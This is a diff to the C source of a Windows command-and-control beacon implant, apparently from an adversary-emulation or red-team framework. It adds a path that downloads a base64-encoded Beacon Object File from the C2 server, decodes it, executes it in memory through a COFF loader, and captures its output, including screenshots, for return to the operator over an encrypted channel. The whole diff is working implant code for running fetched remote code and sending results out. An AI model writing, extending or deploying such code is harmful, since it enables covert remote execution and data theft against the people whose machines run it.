@@ -30,6 +30,121 @@
 #include "COFFLoader.h"
 
 // =================================================================================================
+// BOF OUTPUT CAPTURE (desktop BOF plumbing)
+// While a BOF runs, its BeaconPrintf/BeaconOutput calls stream into a
+// heap buffer the bof: command handler copies into the tasking response,
+// so BOF results reach the operator over the encrypted channel.
+// =================================================================================================
+#define BOF_CAPTURE_MAX (1024 * 1024)
+static char *g_bof_capture = NULL;
+static DWORD g_bof_capture_len = 0;
+static DWORD g_bof_capture_cap = 0;
+static volatile LONG g_bof_capture_active = 0;
+
+static void bof_capture_reset(void)
+{
+    if (!g_bof_capture)
+    {
+        g_bof_capture = (char *)malloc(BOF_CAPTURE_MAX);
+        if (!g_bof_capture)
+        {
+            g_bof_capture_active = 0;
+            return;
+        }
+        g_bof_capture_cap = BOF_CAPTURE_MAX;
+    }
+    g_bof_capture_len = 0;
+    g_bof_capture[0] = '\0';
+    InterlockedExchange(&g_bof_capture_active, 1);
+}
+
+static void bof_capture_end(void)
+{
+    InterlockedExchange(&g_bof_capture_active, 0);
+    if (g_bof_capture)
+        g_bof_capture[g_bof_capture_len] = '\0';
+}
+
+static BOOL bof_capture_debug_line(const char *data, DWORD remaining)
+{
+    if (remaining >= 7 && strncmp(data, "[DEBUG]", 7) == 0)
+        return TRUE;
+    if (remaining >= 5 && strncmp(data, "[BOF]", 5) == 0)
+        return TRUE;
+    return FALSE;
+}
+
+static void bof_capture_append(const char *data, DWORD len)
+{
+    if (!g_bof_capture_active || !g_bof_capture || !data)
+        return;
+    BOOL line_start = (g_bof_capture_len == 0) || (g_bof_capture[g_bof_capture_len - 1] == '\n');
+    for (DWORD i = 0; i < len && g_bof_capture_len < g_bof_capture_cap - 1;)
+    {
+        if (line_start && bof_capture_debug_line(data + i, len - i))
+        {
+            while (i < len && data[i] != '\n')
+                i++;
+            if (i < len)
+                i++;
+            continue;
+        }
+        line_start = FALSE;
+        g_bof_capture[g_bof_capture_len++] = data[i];
+        if (data[i] == '\n')
+            line_start = TRUE;
+        i++;
+    }
+    g_bof_capture[g_bof_capture_len] = '\0';
+}
+
+// The C2 /bof/ endpoint serves base64(obj) + CRLF (the upstream wire
+// format shared with the Linux beacon); decode before handing the raw
+// COFF object to RunCOFF.
+static unsigned char *bof_base64_decode(const unsigned char *src, DWORD src_len, DWORD *out_len)
+{
+    static const signed char table[256] = {0};
+    static int table_ready = 0;
+    unsigned char *dst = NULL;
+    unsigned int acc = 0;
+    int bits = 0;
+    DWORD written = 0;
+
+    if (!table_ready)
+    {
+        for (int i = 0; i < 256; i++)
+            ((signed char *)table)[i] = -1;
+        for (int i = 'A'; i <= 'Z'; i++)
+            ((signed char *)table)[i] = (signed char)(i - 'A');
+        for (int i = 'a'; i <= 'z'; i++)
+            ((signed char *)table)[i] = (signed char)(i - 'a' + 26);
+        for (int i = '0'; i <= '9'; i++)
+            ((signed char *)table)[i] = (signed char)(i - '0' + 52);
+        ((signed char *)table)['+'] = 62;
+        ((signed char *)table)['/'] = 63;
+        table_ready = 1;
+    }
+    dst = (unsigned char *)malloc(src_len / 4 * 3 + 4);
+    if (!dst)
+        return NULL;
+    for (DWORD i = 0; i < src_len; i++)
+    {
+        signed char value = table[src[i]];
+        if (value < 0)
+            continue;
+        acc = (acc << 6) | (unsigned int)value;
+        bits += 6;
+        if (bits >= 8)
+        {
+            bits -= 8;
+            dst[written++] = (unsigned char)((acc >> bits) & 0xFF);
+        }
+    }
+    *out_len = written;
+    return dst;
+}
+
+// =================================================================================================
 // NTAPI TYPE DEFINITIONS (required for NtCreateFile)
 // =================================================================================================
 #ifndef _NTDEF_
@@ -876,26 +991,30 @@ __declspec(dllexport) void BeaconPrintf(int type, const char * fmt, ...) {
     char full_url[512];
     char json[8192];
     va_list args;
-    
+
     va_start(args, fmt);
     int len = vsnprintf(buffer, sizeof(buffer), fmt, args);
     va_end(args);
-    
+
     // vsnprintf error handling
     if (len < 0) {
         fprintf(stderr, "[ERROR] vsnprintf failed\n");
         return;
     }
-    
+
     // Truncate if necessary
     if (len >= sizeof(buffer)) {
         len = sizeof(buffer) - 1;
         buffer[len] = '\0';
     }
-    
+
     fputs(buffer, stdout);
     fflush(stdout);
-    
+
+    // While a BOF runs, every call feeds the encrypted tasking response.
+    if (g_bof_capture_active)
+        bof_capture_append(buffer, (DWORD)len);
+
     // Check sizes before concatenating
     //if (strlen(C2_URL) + strlen(MALEABLE) >= sizeof(full_url)) {
     //    fprintf(stderr, "[ERROR] URL too long\n");
@@ -920,6 +1039,15 @@ __declspec(dllexport) void BeaconPrintf(int type, const char * fmt, ...) {
 }
 
 __declspec(dllexport) void BeaconOutput(int type, const char * data, int len) {
+    // Raw BOF bytes (base64 screenshot payloads) stream into the capture
+    // buffer first; the legacy unencrypted POST only remains as the
+    // no-capture fallback.
+    if (g_bof_capture_active) {
+        if (len < 0) len = 0;
+        if (len > BOF_CAPTURE_MAX) len = BOF_CAPTURE_MAX;
+        bof_capture_append(data, (DWORD)len);
+        return;
+    }
     char * copy = malloc(len + 1);
     if (!copy) return;
     memcpy(copy, data, len);
@@ -5046,20 +5174,27 @@ void BeaconDataSerializeString(char* buffer, int* offset, const char* str) {
 }
 
 void go(unsigned char * bof_data, int bof_size, char * args, int args_len) {
-    BeaconPrintf(CALLBACK_OUTPUT, "[BOF] Downloaded: %d bytes", bof_size);
+    char header[128];
+    int header_len = 0;
 
     if (!args || args_len <= 0) {
         args = "";
         args_len = 0;
     }
 
-    BeaconPrintf(CALLBACK_OUTPUT, "[BOF] Running with argument: '%.*s' (len=%d)", 
-                args_len, args, args_len);
-    
+    header_len = snprintf(header, sizeof(header), "[BOF] %d bytes, args '%.*s'\n", bof_size, args_len, args);
+    if (header_len > 0)
+        bof_capture_append(header, (DWORD)header_len);
+    printf("%s", header);
+    fflush(stdout);
+
     // We no longer need manual alignment here - RunCOFF handles it
     int result = RunCOFF("go", bof_data, bof_size, (unsigned char*)args, args_len);
-    
-    BeaconPrintf(CALLBACK_OUTPUT, "[BOF] RunCOFF result = %d", result);
+
+    snprintf(header, sizeof(header), "[BOF] RunCOFF result = %d\n", result);
+    bof_capture_append(header, (DWORD)strlen(header));
+    printf("%s", header);
+    fflush(stdout);
 }
 
 int hooked()
@@ -5134,7 +5269,10 @@ void handleAdversary(char* command) {
     fflush(stdout);
 
     // --- Initial variables ---
-    char output[8192] = {0};
+    // Static (bss) so a BOF's captured output (base64 desktop captures)
+    // fits without growing the stack frame; single-threaded tasking loop.
+    static char output[BOF_CAPTURE_MAX];
+    output[0] = '\0';
     char error[1024] = {0};
     char id_atomic[37] = {0};
     char line[1024];
@@ -5512,14 +5650,35 @@ void handleAdversary(char* command) {
         if (args) *args++ = 0;
 
         DWORD bof_size = 0;
-        unsigned char * bof_data = DownloadToBuffer(bof_path, &bof_size);
-        if (!bof_data || bof_size == 0) {
+        unsigned char * bof_b64 = DownloadToBuffer(bof_path, &bof_size);
+        if (!bof_b64 || bof_size == 0) {
             snprintf(error, sizeof(error), "Failed to download BOF: %s", bof_path);
             goto send_response;
         }
 
-        go(bof_data, bof_size, args, args ? strlen(args) : 0);
+        DWORD obj_size = 0;
+        unsigned char * bof_data = bof_base64_decode(bof_b64, bof_size, &obj_size);
+        free(bof_b64);
+        if (!bof_data || obj_size == 0) {
+            snprintf(error, sizeof(error), "Failed to decode BOF object: %s", bof_path);
+            goto send_response;
+        }
+
+        bof_capture_reset();
+        go(bof_data, obj_size, args, args ? strlen(args) : 0);
+        bof_capture_end();
         free(bof_data);
+
+        if (g_bof_capture && g_bof_capture_len > 0) {
+            size_t copy_len = (g_bof_capture_len < sizeof(output) - 1)
+                ? g_bof_capture_len
+                : sizeof(output) - 1;
+            memcpy(output, g_bof_capture, copy_len);
+            output[copy_len] = '\0';
+            output_len = copy_len;
+        } else {
+            snprintf(output, sizeof(output), "BOF executed with no captured output");
+        }
         goto send_response;
     }
 
